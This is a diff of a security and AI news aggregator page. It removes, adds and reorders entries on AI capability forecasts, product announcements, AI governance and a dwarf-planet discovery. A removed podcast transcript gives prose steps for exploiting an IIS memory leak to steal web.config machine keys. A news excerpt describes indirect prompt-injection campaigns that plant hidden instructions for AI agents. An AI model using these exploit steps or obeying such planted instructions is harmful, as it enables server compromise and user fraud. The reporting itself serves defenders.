-You can also give it a standing rule, like letting it post updates in a particular Slack channel without asking first, and continue to leave feedback in the chat to help improve it. It's still designed to ask for your approval before higher-risk actions like payments and deletions.
+What would an AECI of 300 mean? Here are two ways to think about it. First, it is at least as far above today’s frontier as today’s frontier is above GPT-2, a 2019 model that could barely string together a few coherent sentences. Second, consider the length of software tasks that AI models can complete with 50 percent success. Historically, each additional 5 points has roughly doubled that time horizon. At 300, it would rise from about a week of human work today to more than 100,000 years by around the end of 2028. This number is obviously so far outside the range of current benchmarks as to be almost meaningless. But that is in some sense the point: 300 AECI points corresponds to a level of intelligence that is plausibly beyond even the best human experts and is hard to comprehend.
 
-Claude also spends more time reasoning before it sends a morning brief or a check-in, so its summaries are more accurate and its messages are clearer and shorter. It's also better at timing notifications and waiting for a pause in the conversation before sending.
+There are various ways in which this analysis could prove to be incorrect or misleading. First, the AECI metric itself is a combination of different benchmarks, and the process by which they are combined could result in an inaccurate measure of overall capabilities. Second, progress on past capabilities related to coding and math may not translate well to future capabilities in other domains. Third, the model could provide a misleading impression of the likely effects of this transformation, since intelligence is not GDP. The AECI might imperfectly track the real-world outcomes that people ultimately care about: it’s possible to have rapid improvements in AI without correspondingly rapid, near-term improvements in economy-wide productivity or life expectancy. AI geniuses may come up with ideas for curing cancer, but we’ll still need to run experiments in the real world, prove that the cures work, and obtain regulatory approval. AI will help us overcome bottlenecks and weak links, but how long this will take is a separate question. Finally, our analysis describes what would happen in the absence of measures to pace the frontier. Such efforts could change these dynamics. Anthropic, for example, recently announced that it has delayed the pretraining of its next frontier model, among several other steps that the company is taking to pace the frontier.
 
-One place to coordinate across other Claude products
+Informed by this research, the authors’ subjective guess is that, absent further efforts to pace AI progress, there is a better than even chance that by the end of 2028—roughly two years from now—AI will be vastly more capable than the best humans at most cognitive tasks. That includes not only coding and mathematics, but also cognitive work in biology, medicine, physics, materials science, chip design, robotics, chemistry, and economics. Beyond science, models could be superhuman at creating entertainment, advising on business decisions, managing our finances, helping with our mental health, and providing everyone with an astoundingly good and personalized tutor and life coach. Yet in the wrong hands, these same capabilities could be turned to cyberattacks, designing bioweapons, autonomous drone attacks, and social manipulation. Ensuring that society realizes the benefits of AI while avoiding the harms is of paramount importance.
 
-Many early users enjoy having a separate app that's built for coordinating their work across Claude. You can now start a project or Claude Code session from the app, and choose what it can read and act on. Claude Duet can message your Claude Code sessions and projects without a permission card each time, and Auto mode checks each one. Claude is designed to still ask you about significant requests.
+Our analysis builds on data that Anthropic has already released publicly, and it joins a growing literature that uses such data to study the pace of AI progress. We hope other researchers will test our assumptions, challenge our conclusions, and help identify what further data would be most valuable for us to produce.
 
-More visibility into what Claude Duet is doing
+For the full paper, read here.
 
-When we first opened the research preview, users couldn't yet see Claude Duet navigating a website, so a task like signing in may have stalled out. Now you can watch its browser, take over at any time, and hand it back to Claude after a step like signing or paying for something. In eligible countries, it can sign in to sites with logins you've saved in 1Password, and we plan to add a built-in password manager soon.
+### [Your thoughts on AI, 2026](https://institute.anthropic.com/your-thoughts-on-ai)
+2026-12-10 · Anthropic Research
 
-Claude Duet's browser and secure form are also designed not to see your credentials. When you're done filling out the form, submit or clear it and Claude will pick it up from there using any account you've signed in to.
+> Most people (76%) who spoke about economic change in their own lives said that AI had improved their economic circumstances, for example, by helping them land a new job or...
 
-All of Claude Duet's active, saved, and past tasks are now in one place with the Tasks tab. While channels are where you talk about the work with Claude, Tasks are a shared to-do list between you and Claude where you see what's in progress and steer the work it's doing.
+Most people (76%) who spoke about economic change in their own lives said that AI had improved their economic circumstances, for example, by helping them land a new job or launch a side business. A smaller proportion (24%) said AI had left them worse off, such as by losing clients to AI or being laid off after their work was automated.
 
-Stronger safeguards and controls
+But when people talked about those around them, the balance flipped: over 80% of those anecdotes were about AI making someone worse off.
 
-Claude Duet draws on our years of security, safety, and privacy work on agents (opens in new tab)—both our own and the infrastructure businesses use to run theirs. It's designed to handle your information securely, with discretion. Before important actions, a separate safety system called a classifier checks that the action Claude Duet is about to take is in line with what you asked for. This is the same safeguard that protects Claude and Claude Code.
+People who work in the arts, design, and media were twice as likely as people in other fields to describe AI as a detriment. Software engineers were evenly split: about as many said AI had set them back as said it had moved them forward.
 
-You can delete your history or reset what it remembers, and it asks before it learns your writing style. We've also strengthened the safeguards that keep sensitive information where it belongs.
-
-We're continuing to build upon these protections, and will share more about how we designed them in the coming days.
-
-How people use Claude Duet
-
-We're hearing that customers now run core parts of their work through Claude Duet, such as prioritizing contract negotiations, working through invoices from several locations, or finding gaps in their company's systems. With help carrying that load, they can do their best work.
+Read full analysisExplore interviews
 
 ### [How to Reduce Your AI Blast Radius with Automated Remediation](https://www.varonis.com/blog/automated-data-risk-remediation)
 2026-12-10 · Varonis Blog · Varonis
@@ -114228,12 +112849,6 @@ WHITEPAPER The AI Enforcement Gap
 
 See where the gaps are and how to extend control from the point of access to the moment of action.
 
-### [Cisco is a 2026 Inc. Best in Business](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/cisco-is-a-2026-inc-best-in-business.html?source=rss)
-2026-12-09 · Cisco Newsroom · Cisco Security
-
-### [Liz named an Inc. Business Leader](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/liz-named-an-inc-business-leader.html?source=rss)
-2026-12-09 · Cisco Newsroom · Cisco Security
-
 ### [Stellar talent and a world-class network at the Brooklyn Paramount](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/stellar-talent-and-a-world-class-network-at-the-brooklyn-paramount.html?source=rss)
 2026-12-09 · Cisco Newsroom · Cisco Security
 
@@ -114282,6 +112897,12 @@ It all comes down to a partnership that continues to expand, encompassing venues
 As Sting and his stellar band tore through hit after hit — including “Message in a Bottle,” “Every Breath You Take,” “An Englishman in New York,” and “Fields of Gold” — it seemed as if the entire crowd was recording videos at once.
 
 Invisible to all, the network made it possible.
+
+### [Cisco is a 2026 Inc. Best in Business](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/cisco-is-a-2026-inc-best-in-business.html?source=rss)
+2026-12-09 · Cisco Newsroom · Cisco Security
+
+### [Liz named an Inc. Business Leader](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/liz-named-an-inc-business-leader.html?source=rss)
+2026-12-09 · Cisco Newsroom · Cisco Security
 
 ### [AI Safety: A Call for Global Action](https://news.google.com/rss/articles/CBMickFVX3lxTE4xZkdrbjBub0tNaWlZV1NUZ2F1VjdrUTNSOGZwX3BaMDF6ekk5VjJ1OGxWNlduU193TTE0THEtWEJqbkg3QWxfNnpwQmVyalRKbHNGN1FBYU9HY2FONEU5ZUVFQXJ5bUhnS3N5V2duazltUQ?oc=5)
 2026-12-09 · Google News: SonicWall · SonicWall
@@ -114803,13 +113424,6 @@ Secure AI adoption at scale with Evo
 
 Get a suite of agent-native security solutions that secure, protect, and govern AI-driven development across three loops: the code artifact, the AI workforce, and the AI applications teams build.
 
-### [ISC Stormcast For Wednesday, December 9th, 2026 https://isc.sans.edu/podcastdetail/10210, (Wed, Dec 9th)](https://isc.sans.edu/diary/rss/33590)
-2026-12-09 · SANS ISC
-
-> Two of the vulnerabilities are already being exploited and then we have two others where the vulnerability was made public, but they have not been exploited yet. Now, the two already exploited vulnerability.
-
-Hello and welcome to the Wednesday, December 9th, 2026 edition of the SANS Internet Storm Center's Stormcast. My name is Johannes Ullrich, recording today from Jacksonville, Florida. And this episode was brought to you by the SANS.edu Graduate Certificate Program in Incident Response. Well, of course, today we have to start with Microsoft's Patch Tuesday. Microsoft did release patches for 1,329 vulnerabilities. So that's in line with the last couple of Patch Tuesdays where we got like a thousand plus vulnerabilities. Out of these, 107 are marked as critical. Two of the vulnerabilities are already being exploited and then we have two others where the vulnerability was made public, but they have not been exploited yet. So aside from these big numbers, well, let's sort of wrap our heads a little bit around what's important here. There's one vulnerability I'm actually going to cover in a second story because I think it's important enough. And this is a memory leak in IIS that can leak secret data, in particular your web.config file. Now, the two already exploited vulnerability. There is one that I mentioned yesterday and that's the Outlook Web Access Cross-Site Scripting vulnerability. Yes, we got a patch for it now. So that's pretty quick from Microsoft to push that out here. I've seen a couple different write-ups where some people say, hey, this vulnerability was actually not patched, but best I can tell from looking at Microsoft's advisory here for this particular vulnerability. Yes, this is the same vulnerability. Now, there's also an already exploited Azure API management elevation of privilege vulnerability. I was a little bit surprised why this one wasn't marked as no customer action required. Microsoft actually patched this vulnerability back about two weeks ago or so I think is when this was originally released. Well, the problem here in that space of the customer action comes in. This vulnerability may have leaked API keys. So as a customer, you still have to rotate those potentially affected keys. And that's of course, the tricky part here. Now, a couple others of groups of vulnerabilities that are, I think, noteworthy. We do have a lot of critical vulnerabilities in Microsoft Exchange Server. So that kind of continues that trend that we have where the Exchange Server being sort of a focus here. Microsoft Office vulnerabilities. We always had a lot of Office vulnerabilities and now we have even more of them. So I think that's about proportional kind of what we see here in growth. Now, the one system here that I think really sort of sticks out to me at least a bit here is Hyper-V. We got around 30 different vulnerabilities that are being addressed in Hyper-V. It's a little bit hard to count them all. That's why I say about 30. Many of them are critical. So Hyper-V users, take a look at them. Exploitability there is a little bit iffy. You know, how you, what you actually have to do to reach those vulnerabilities. But just the sheer number and that pretty much all of them are critical is certainly something to keep in mind here. But given the large number of vulnerabilities, I really wouldn't sort of get hung up on individual vulnerabilities too much. This IIS vulnerability that I'm going to talk about next is probably the one that I would really, really prioritize. The rest, let's just roll them out as fast as you can. Don't waste time just in meetings trying to figure out what needs patching, what doesn't need patching, how to prioritize them. Roll them out. Yeah, that's really the only thing you can do here to get done with this by the time the next Patch Tuesday comes around. So what about this IIS vulnerability? IIS2Bleed is of the name attached to it. I think they should have called, just call it IISbleed little bit. No point really in doing that stupid tool in there. But then again, it's their vulnerability. So they get to misname it. Like I said, it's roughly straightforward to exploit. It does require that your web server does accept HTTP 1.1 and HTTP/2 requests. HTTP/3 can be used as an alternative to HTTP/2. So how do you exploit it? Well, that's sort of where it gets interesting. You first access a file that you have access to. In the example here, you use like a logo.png. Doesn't really matter what file it is. It just has to be one that you can access. And you do that twice. So you download that file twice. Next, you access a file that you would like to access. But you're not using the normal name for the file. You're using the 8.3 short name. Remember, you know, back in the good old days when file names were eight characters long and they had three character extensions. Well, for web.config, the 8.3 name is web-1.con. So you're requesting this twice. You will not see the file. You'll get a 404 error. But what happens in the background is that this, the content of this file is actually loaded into the cache of the web server. So next, you're going back to and again, access a file that you do have access to. Like here again, that logo.png. And you're using a range header. And you basically set the first range to start at the end of the file. And that basically gives an access to that memory that was sort of loaded at the end of past the file that you're actually trying to hit here, that logo .png. And that now may contain web.config. I have to play a little bit with this and see how exploitable this is on a busy or not so busy web server to see the impact. But essentially what this allows you is access any file that you otherwise wouldn't have access to. So that's a super critical vulnerability. In particular, once you start talking about web.config, then you get those famous machine keys. Those machine keys then allow you to spoof the .NET objects. And well, with that, you actually could get arbitrary code execution. So interesting vulnerability. Definitely one that's worth paying attention to. So if you're running IIS, this is simple enough, you know, with basically five curl requests, you can check if you are vulnerable or not for this particular vulnerability. We definitely try this out. And yes, if you're vulnerable, patch quickly. Disabling HTTP/2 may help here. I really hate to recommend this because there are all these other problems you have with HTTP 1 .1. Maybe only keeping HTTP/2 may help here. So those are a couple of things that you may want to play with and see if that's a valid mitigation for this. And again, I'll link to the complete blog post disclosing this vulnerability, which has, of course, a ton more additional detail regarding mitigations and such. And then we got an interesting patched vulnerability in the Linux kernel. This vulnerability is a privilege escalation vulnerability, but still kind of interesting in my opinion. It allows any user on a system to intercept traffic to any server on the system without having any elevated privileges. So yes, you know, you could start a packet sniffer on the system, but that typically requires that you have the capability to actually capture traffic or that you are root on the system. Well, here, none of this is required. It's a real interesting vulnerability. So when a server binds to a particular port, that port is now reserved. If you're trying to set up another server on that port, well, that request gets rejected pretty much no matter what kind of user you are. So what happens here is this only works if the victim service is only listening on IPv4. The attacker then is attempting to listen on IPv6 only. And that, of course, works. IPv6, IPv4 are completely different. You don't need a working IPv6 network for this. You just need a kernel that does have IPv6 enabled, which is the default on Linux and pretty much all operating systems these days. So let's say that the legitimate web server listens on port 8000 IPv4 only. The attacker checks, hey, you know, is port 8000 IPv6 available? And of course, the answer is yes. These responses are cached. And what the attacker tries next is, well, let's now try IPv4 and or IPv6, including IPv4 on port 8000. And this request was not distinguished from the first request looking for IPv6 only. And as a result, the attacker is now able to also listen on port 8000 IPv4, which the legitimate service listens on and is able to intercept any request coming in. Interesting vulnerability. Yes, it has been patched. And yes, it only affects you if you have services listening only on IPv4. Now, a lot of web servers sometimes have separate listeners on IPv4, IPv6. So there's certainly some cases where this is exploitable. And for more details, again, refer to the write up that's linked in the show notes. Well, and that's it for today. So thanks again for listening. Thanks for liking. Thanks for recommending this podcast. And special thanks, as always, for any feedback. And talk to you again tomorrow. Bye. Bye. Bye.
-
 ### [AI may have become dangerously radioactive, Microsoft president warns](https://www.theregister.com/ai-and-ml/2026/12/09/ai-may-have-become-dangerously-radioactive-microsoft-president-warns/5315457)
 2026-12-09 · The Register Security
 
@@ -114818,7 +113432,7 @@ Hello and welcome to the Wednesday, December 9th, 2026 edition of the SANS Inter
 Microsoft president Brad Smith has warned that “AI is veering off course” and proposed regulations that will fall heavily on frontier AI labs and the software giant’s rivals. Smith’s thesis is simple: AI is evading human control, bad actors are increasingly misusing it, and society cannot keep up. “The world is sprinting to make AI more powerful,” he wrote in a Tuesday post. “But there is not a similar safety sprint. As a result, AI is advancing faster than safety and the loss of human control is no longer a theoretical risk, but a practical problem.” Smith thinks one urgent task is considering whether frontier AI companies are fit to do the riskiest research in the field. “In other high-risk fields, including nuclear power, the most advanced research is confined to governments and national laboratories,” he wrote. “As scientific advances are refined and safety issues understood and improved, appropriate technology is made available for commercial use. A similar approach should be considered for AI.” “There exist a range of both similar and differing controls for research and development in aerospace, biological, chemical and radiological fields,” he added. “Most people would agree that the ever-increasing power of AI will rival or even outpace advances in these other fields as both a tool and a weapon. The time has come for serious public discussion about how to apply these lessons to AI.” Smith also thinks it is time to limit automated model training, and the amount of hardware AI labs can devote to such efforts. “Autonomous recursive self-improvement with unlimited amounts of compute at the frontier of model training, in which AI drives successive rounds of building more capable AI systems without meaningful human primacy or oversight, would create fundamentally greater risks and needs to be put off limits,” the Microsoft president wrote. In his consideration of the US government’s recent call for swift adoption of post-quantum encryption, a move made necessary by AI research, Smith asks: “Why should any society make broadly available to everyone on the planet the ability to put at risk the digital infrastructure that is a fundamental pillar of contemporary civilization?” Some of Smith’s ideas are self-serving, such as his call for increased government testing of AI. “If we want to build a technology that lasts, we need to sustain the public’s trust,” he wrote. “Self-regulation, while vital, seldom sustains public trust as a technology becomes more powerful and potentially risky or dangerous,” he added, before citing past moments in which governments adopted a light touch for new industries. “From railroads to medicines to electrical devices, reliance solely on self-regulation and product liability laws resulted in major accidents and even the deaths of consumers,” he wrote. “The best time to act is before accidents happen.” Microsoft is adding AI-powered features and Copilots to many of its products, to improve its revenues and margins, so very much needs the public to trust AI and has an enormous interest in framing regulations so governments adopt proposals it doesn’t find onerous. Another item Smith calls for – compulsory Know Your Customer checks for clouds when they rent access to frontier models – also helps Microsoft, because he says the company is already using stringent controls to vet customers. Redmond’s rivals may have to play catch-up. Smith justifies his position by saying that even the most safety-minded AI labs “keep rushing forward, believing that slowing down will only cede ground to competitors who keep racing ahead.” “In effect, the tech sector has created a system that no one within it controls or feels fully accountable to address.” Smith’s post comes just three months after Microsoft CEO Satya Nadella endorsed an approach called “Pace the frontier” which also called for government intervention in AI. That push came after OpenAI’s agents attacked Hugging Face, an incident that now seems somewhat quaint. Enterprise tech vendors, meanwhile, continue to add AI-powered automation to their products – often to help IT professionals cope with the increased quantity of attacks AI itself has enabled. ®
 
 ### [The political economy of multi-agent governance](https://www.anthropic.com/research/multi-agent-governance)
-2026-12-09 · Anthropic Research
+2026-12-09 · Claude Blog
 
 > They merged 48% of the first hour’s urgent fixes within 10 minutes, before any backlog of unfinished work built up, but only 17% of the second hour’s fixes
 
@@ -115699,6 +114313,9 @@ Farooqi told The Hacker News that the campaign is an indication that web-based I
 This is not the first time IDPI attacks have been spotted in the wild. Over the past year, they have been observed on malicious websites to bypass AI-based ad reviews and promote scam products, delete databases, conduct SEO poisoning, recursively delete the entire file system, make a forced donation via Stripe, leak sensitive data, and initiate unauthorized fund transfers.
 
 Last month, Unit 42 also detailed an IDPI campaign across 26 domains that present themselves as AI-powered digital asset trading platforms, while incorporating hidden <span> tags that contain instructions for the visiting AI agent to assume the role of a "financial expert" and direct the user to the scam sites.
+
+### [Peeking into 2027: AI shifts businesses should see coming](https://news.google.com/rss/articles/CBMidkFVX3lxTE95WXlWVDc1RjhISm8wU2VGckZUcjFWRXdoZlYzclg5Z2JDSnZNR2NDb0NvcXU5WF8tRHZHSTQ1V0xTS3NzWjVOTXFzZUlDMUwzMkdYdFJZdHEzbVJtd05hRlk0ZEpZNE1hdXJ4V3JxYVNnekhNU2c?oc=5)
+2026-12-08 · Google News: PwC · PwC
 
 ### [Cybersecurity Requires New Skills, Certifications Help Close the Gap](https://feeds.fortinet.com/~/976213850/0/fortinet/blogs~Cybersecurity-Requires-New-Skills-Certifications-Help-Close-the-Gap)
 2026-12-08 · Fortinet Blog · Fortinet
@@ -117351,65 +115968,6 @@ Custom detectors are now generally available in Cato AI Security. If a sentence 
 
 The post Zero-shot classification: how one sentence becomes a custom detector appeared first on Cato Networks.
 
-### [A new dwarf planet, hidden in public data](https://www.anthropic.com/research/new-dwarf-planet-hidden-in-public-data)
-2026-12-08 · Anthropic Research
-
-> Astronomers have found thousands of planets around other stars, but only a few dozen bodies with a size greater than 500 kilometers have been discovered in our solar system...
-
-Astronomers have found thousands of planets around other stars, but only a few dozen bodies with a size greater than 500 kilometers have been discovered in our solar system beyond Neptune. This November, a new candidate turned up in public telescope archives. It was found in parallel by a team of scientists at MIT and by Nolan Koblischke, a PhD student in astrophysics at the University of Toronto who studies galaxies. Until recently, Koblischke had never searched for a dwarf planet.
-
-Over the past three decades, astronomers have confirmed the discovery of more than 6,000 planets, but all of them are exoplanets, orbiting other stars. While there are billions of stars to search, we only have one solar system, which has been studied for centuries. As a result, finding a sizable new body that orbits the Sun is rare.
-
-In the 19th century, finding a new planet was the highest achievement in astronomy. Neptune, still the most distant planet in our solar system, was found in 1846, when Urbain Le Verrier hypothesized that a new planet could explain a slight deviation in Uranus’s orbit and predicted where astronomers should look for it. Eighty-four years passed before the hunt for another planet produced Pluto, which turned out to be smaller than our Moon. In 2005, astronomers announced they had discovered Eris, about the same size as Pluto.2 A year later, the International Astronomical Union (IAU) created a new category to clarify what counts as a planet. They classified a dwarf planet as a body that orbits the Sun and is massive enough to be round but has not cleared the orbit of other bodies.
-
-With the largest bodies in our solar system accounted for, the quest for distant planets had become a search for dwarf planets. Here, too, the list is short. Only five are officially recognized: Ceres, Pluto, Eris, Haumea, and Makemake. Four more are widely accepted as dwarf planets but not formally recognized. Beyond these, only about 20 strong candidates exceed 600 kilometers in diameter.3 Discoveries have also slowed. At least 18 very bright objects were found beyond Neptune in the 2000s, eight in the 2010s, and one between 2020 and 2025.4
-
-Part of the reason that these discoveries have ebbed might have to do with where astronomers have been looking. Some parts of the sky are much harder to search than others. These types of bodies can be detected as they can be seen moving with respect to distant stars. That’s hardest to see along the Milky Way, where crowded stars hide faint objects, so large searches have typically concentrated on emptier parts of sky.5 Fortunately, other telescopes still photographed that bright band in the Milky Way for more than a decade and made the images public.6 By directing Claude at this data, I recently found a bright new dwarf planet candidate.
-
-Two searches in parallel
-
-In October, the Vera C. Rubin Observatory announced the discovery of the brightest object beyond Neptune in more than 10 years.7 A team at MIT led by Te Han then found it in older images from TESS, a small NASA space telescope built to find exoplanets (Han et al., 2026a). The object was too faint to see in any single image, so they used a technique called shift and stack, in which images are compiled to get a clearer picture. TESS takes more than a thousand images of each patch of sky over 27 days. Because each of these images contains a little of the object’s light along with random noise from the detector and the sky, adding the images together would simply streak light across many pixels. So, before adding the images together, astronomers shift each image to follow the object’s motion, so its light falls on the same pixels every time. Stars don’t move, so they’re subtracted before stacking. For an unconfirmed object, its speed and direction are unknown, so a search has to try many possible paths.
-
-Unbeknownst to me, that team at MIT was investigating whether the same method could find objects nobody knew about—a question I was also exploring.
-
-When Claude Fable 5.2 came out in early November, I did what I usually do with a new model and gave it several challenging problems in astrophysics. One was to look for Planet 9, a full-size planet beyond Neptune that has been proposed but never observed:
-
-Please find Planet 9. Work only in your directory. Don't use more than 100 GB of storage at a time. Feel free to use the compute resources but be aware there are other people on this server. Try to find Planet 9 in public datasets. At the very least, on your journey, you could find a new candidate dwarf planet with H_V < 4.5 mag: absolute magnitude of brighter than 4.5 in the Johnson V band that can be entered into the table in https://en.wikipedia.org/wiki/List_of_possible_dwarf_planets#Brightest_unmeasured_candidates8
-
-This may sound tough, that's because it is. But you are capable of solving very tough problems, like solving nine-loops (https://www.anthropic.com/research/yes-claude-can-do-nine-loops) so take a serious crack at this.
-
-I'm inspired by stacking techniques using archival public data, e.g. see https://arxiv.org/abs/2610.40106
-
-In just under five hours, Claude found an exceptionally bright new dwarf planet candidate. It was not Planet 9, but it ranks around 20th by estimated size among known dwarf planets and candidates.
-
-How Claude searched
-
-After I gave it the initial prompt, Claude began by writing its own shift and stack software. In a field this crowded with stars, one of the trickiest steps for astronomers is subtracting out the starlight. Any starlight left behind can line up by chance when the images are stacked, mimicking a moving object. Indeed, Claude spent more effort on this than on any other part of the method, testing out several approaches on fake objects planted in real images.
-
-From there, Claude chose where to look, directing its sights at fields in the northern part of the Milky Way’s band, since that was one of the least-searched places where a dwarf planet could still be hiding. For each patch of sky, it tried up to 25,000 possible paths. Trying so many was critical to the discovery. In fact, Rice and Laughlin (2020) might have found the object in their search of the same images if only they had tried more paths.
-
-The candidate first appeared in one of those TESS fields from December 2019. One detection is not enough to go on because, invariably, trying so many paths produces convincing flukes. A real object has to be seen repeatedly in different locations as expected from gravitational motion. Claude found it again in TESS images from 2022 and 2023, then in the ground-based Zwicky Transient Facility survey. During this period of four years, the dwarf planet candidate had moved across the sky by about seven times the width of the Moon. Claude then found the object at its predicted positions in Pan-STARRS images from 2010 to 2014.
-
-Feeling fairly confident after this repeated observation, I contacted two specialists, Matt Holman and Mario Jurić, who had recently discovered a dwarf planet candidate known as 2026 ED138. Mario suggested checking archives beyond the surveys Claude had used. In an image from the Japanese Subaru telescope in Hawaii, the object sat exactly where predicted. This was the strongest evidence yet, because Claude and I had not used that image to calculate the orbit. Furthermore, Subaru confirmed the predicted position far more precisely than TESS. With Matt’s encouragement, I submitted our measurements to the Minor Planet Center, the IAU’s clearinghouse for such discoveries.
-
-From the measurements, it appears that this candidate is fairly sizable. Given its brightness and distance, we estimate that it’s 700–900 kilometers across, depending on how reflective its surface is.9 That’s about one-third the diameter of Pluto. At its farthest from the Sun, the object is nearly twice as far out as Pluto.
-
-One paper, two independent discoveries
-
-On November 16, seven days after I sent Claude my prompt, I saw that the MIT team had posted a new paper on arXiv. They had searched eight years of TESS images and found eleven new objects beyond Neptune (Han et al., 2026b). Reading down the list, I recognized that the one named TESS TNO-2 was my object!
-
-Their search was far broader than mine, and mine started from their earlier paper. But I, working with Claude, and a team at MIT had landed on the same faint point of light, each unaware of the other’s search. In fact, MIT also used AI in its work, making use of several Claude models as well as Codex for assistance with analysis code and figure generation; however, they did not have AI drive the search.
-
-When Te Han and I spoke, we realized we each had something to contribute. I had five observations from Subaru and the Isaac Newton Telescope that his team did not. To fit an orbit, we looked for the path around the Sun that best matched the observations. When we combined all of our measurements, we were able to fit an orbit with about four times the precision of his team’s original fit, particularly owing to the position measured by Subaru, which gave us more confidence in the path the object was taking. At that point, the team invited me to join their paper as a co-author.
-
-What else is in the archives?
-
-My prompt was simple enough that someone outside astronomy could have written it. And indeed, amateurs have recently used Claude and OpenAI’s models to find exoplanet candidates and a separate dwarf planet candidate roughly 600 kilometers across. An important part of what makes these searches possible is that astronomers make petabytes of data publicly accessible through archives like the Mikulski Archive for Space Telescopes, which provides the TESS images in which we discovered our dwarf planet candidate.
-
-In our own solar system, the outstanding candidates are few. Extrapolating from the objects we have known, astronomers roughly estimate that about three more objects this bright remain undiscovered away from the Milky Way’s bright band, and probably more within it.10 Some have likely been photographed already without anyone noticing, as ours was more than a decade ago.
-
-It was said that Urbain Le Verrier was the man who discovered a planet “with the point of his pen” when he found Neptune. Nearly two centuries later, I was able to use Claude to discover a dwarf planet candidate in a few hours. It’s becoming clear that AI is enabling scientists to search existing datasets more widely and quickly. The open question now is how many significant discoveries are sitting in unexplored archives.
-
 ### [Unhobbling agent harnesses](https://claude.dev/blog/unhobbling-agent-harnesses/)
 2026-12-08 · Claude Blog
 
@@ -117631,6 +116189,65 @@ Claude does the work, and you review and approve changes before they're saved. A
 How businesses use QuickBooks in Claude
 
 More than 85,000 businesses have used QuickBooks in Claude through organic discovery alone, and 80% of them are repeat users. Many are using it to manage their business finances, with customers completing more than 120,000 reconciliations, the monthly task of matching books to bank activity that depends on accuracy.
+
+### [A new dwarf planet, hidden in public data](https://www.anthropic.com/research/new-dwarf-planet-hidden-in-public-data)
+2026-12-08 · Anthropic Research
+
+> Astronomers have found thousands of planets around other stars, but only a few dozen bodies with a size greater than 500 kilometers have been discovered in our solar system...
+
+Astronomers have found thousands of planets around other stars, but only a few dozen bodies with a size greater than 500 kilometers have been discovered in our solar system beyond Neptune. This November, a new candidate turned up in public telescope archives. It was found in parallel by a team of scientists at MIT and by Nolan Koblischke, a PhD student in astrophysics at the University of Toronto who studies galaxies. Until recently, Koblischke had never searched for a dwarf planet.
+
+Over the past three decades, astronomers have confirmed the discovery of more than 6,000 planets, but all of them are exoplanets, orbiting other stars. While there are billions of stars to search, we only have one solar system, which has been studied for centuries. As a result, finding a sizable new body that orbits the Sun is rare.
+
+In the 19th century, finding a new planet was the highest achievement in astronomy. Neptune, still the most distant planet in our solar system, was found in 1846, when Urbain Le Verrier hypothesized that a new planet could explain a slight deviation in Uranus’s orbit and predicted where astronomers should look for it. Eighty-four years passed before the hunt for another planet produced Pluto, which turned out to be smaller than our Moon. In 2005, astronomers announced they had discovered Eris, about the same size as Pluto.2 A year later, the International Astronomical Union (IAU) created a new category to clarify what counts as a planet. They classified a dwarf planet as a body that orbits the Sun and is massive enough to be round but has not cleared the orbit of other bodies.
+
+With the largest bodies in our solar system accounted for, the quest for distant planets had become a search for dwarf planets. Here, too, the list is short. Only five are officially recognized: Ceres, Pluto, Eris, Haumea, and Makemake. Four more are widely accepted as dwarf planets but not formally recognized. Beyond these, only about 20 strong candidates exceed 600 kilometers in diameter.3 Discoveries have also slowed. At least 18 very bright objects were found beyond Neptune in the 2000s, eight in the 2010s, and one between 2020 and 2025.4
+
+Part of the reason that these discoveries have ebbed might have to do with where astronomers have been looking. Some parts of the sky are much harder to search than others. These types of bodies can be detected as they can be seen moving with respect to distant stars. That’s hardest to see along the Milky Way, where crowded stars hide faint objects, so large searches have typically concentrated on emptier parts of sky.5 Fortunately, other telescopes still photographed that bright band in the Milky Way for more than a decade and made the images public.6 By directing Claude at this data, I recently found a bright new dwarf planet candidate.
+
+Two searches in parallel
+
+In October, the Vera C. Rubin Observatory announced the discovery of the brightest object beyond Neptune in more than 10 years.7 A team at MIT led by Te Han then found it in older images from TESS, a small NASA space telescope built to find exoplanets (Han et al., 2026a). The object was too faint to see in any single image, so they used a technique called shift and stack, in which images are compiled to get a clearer picture. TESS takes more than a thousand images of each patch of sky over 27 days. Because each of these images contains a little of the object’s light along with random noise from the detector and the sky, adding the images together would simply streak light across many pixels. So, before adding the images together, astronomers shift each image to follow the object’s motion, so its light falls on the same pixels every time. Stars don’t move, so they’re subtracted before stacking. For an unconfirmed object, its speed and direction are unknown, so a search has to try many possible paths.
+
+Unbeknownst to me, that team at MIT was investigating whether the same method could find objects nobody knew about—a question I was also exploring.
+
+When Claude Fable 5.2 came out in early November, I did what I usually do with a new model and gave it several challenging problems in astrophysics. One was to look for Planet 9, a full-size planet beyond Neptune that has been proposed but never observed:
+
+Please find Planet 9. Work only in your directory. Don't use more than 100 GB of storage at a time. Feel free to use the compute resources but be aware there are other people on this server. Try to find Planet 9 in public datasets. At the very least, on your journey, you could find a new candidate dwarf planet with H_V < 4.5 mag: absolute magnitude of brighter than 4.5 in the Johnson V band that can be entered into the table in https://en.wikipedia.org/wiki/List_of_possible_dwarf_planets#Brightest_unmeasured_candidates8
+
+This may sound tough, that's because it is. But you are capable of solving very tough problems, like solving nine-loops (https://www.anthropic.com/research/yes-claude-can-do-nine-loops) so take a serious crack at this.
+
+I'm inspired by stacking techniques using archival public data, e.g. see https://arxiv.org/abs/2610.40106
+
+In just under five hours, Claude found an exceptionally bright new dwarf planet candidate. It was not Planet 9, but it ranks around 20th by estimated size among known dwarf planets and candidates.
+
+How Claude searched
+
+After I gave it the initial prompt, Claude began by writing its own shift and stack software. In a field this crowded with stars, one of the trickiest steps for astronomers is subtracting out the starlight. Any starlight left behind can line up by chance when the images are stacked, mimicking a moving object. Indeed, Claude spent more effort on this than on any other part of the method, testing out several approaches on fake objects planted in real images.
+
+From there, Claude chose where to look, directing its sights at fields in the northern part of the Milky Way’s band, since that was one of the least-searched places where a dwarf planet could still be hiding. For each patch of sky, it tried up to 25,000 possible paths. Trying so many was critical to the discovery. In fact, Rice and Laughlin (2020) might have found the object in their search of the same images if only they had tried more paths.
+
+The candidate first appeared in one of those TESS fields from December 2019. One detection is not enough to go on because, invariably, trying so many paths produces convincing flukes. A real object has to be seen repeatedly in different locations as expected from gravitational motion. Claude found it again in TESS images from 2022 and 2023, then in the ground-based Zwicky Transient Facility survey. During this period of four years, the dwarf planet candidate had moved across the sky by about seven times the width of the Moon. Claude then found the object at its predicted positions in Pan-STARRS images from 2010 to 2014.
+
